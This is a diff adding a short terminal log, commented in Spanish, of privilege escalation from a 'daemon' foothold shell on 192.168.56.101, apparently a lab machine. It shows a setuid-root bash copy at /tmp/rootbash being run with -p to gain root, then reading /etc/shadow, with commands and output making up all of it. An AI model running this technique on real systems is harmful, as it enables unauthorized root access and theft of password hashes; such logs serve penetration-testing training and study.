@@ -1,0 +1,12 @@
+# Escalada ejecutada desde la shell daemon (foothold) sobre 192.168.56.101
+id
+uid=1(daemon) gid=1(daemon) groups=1(daemon)
+ls -l /tmp/rootbash
+-rwsr-xr-x 1 root root 725136 2026-12-11 17:20 /tmp/rootbash
+/tmp/rootbash -p
+rootbash-3.2# id
+uid=1(daemon) gid=1(daemon) euid=0(root) groups=1(daemon)
+rootbash-3.2# whoami
+root
+rootbash-3.2# cat /etc/shadow | head -n 1 | cut -d: -f1
+root
